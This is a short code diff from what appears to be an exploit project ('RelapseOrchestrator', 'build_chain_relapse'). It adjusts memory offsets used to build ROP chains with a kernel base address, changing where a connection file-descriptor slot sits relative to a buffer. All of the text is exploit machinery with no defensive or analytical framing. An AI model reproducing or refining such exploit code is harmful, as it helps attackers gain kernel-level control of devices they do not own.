@@ -114,7 +114,7 @@ class RelapseOrchestrator(RelapseStageMixin):
 
         buf_off = rop.N_BUF_RECV
         self.BUF = N + buf_off
-        self.CONN_FD_LOC = self.BUF + 0x1000
+        self.CONN_FD_LOC = self.N + rop.N_OFF_CONN_FD
         self.SCRATCH = self.BUF + 0x2000
         self.CHAIN_A = N + buf_off + 0x7E90
         self.CHAIN_B = N + buf_off + 0x41E90
@@ -931,7 +931,7 @@ def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko):
     BUF = N + buf_off
     CHAIN_B = N + buf_off + 0x41E90
     RELOAD_SIZE = 0xC000
-    CONN_FD_LOC = BUF + 0x1000
+    CONN_FD_LOC = N + rop.N_OFF_CONN_FD
 
     r = Rop(N, LC, LK_base, base)
 
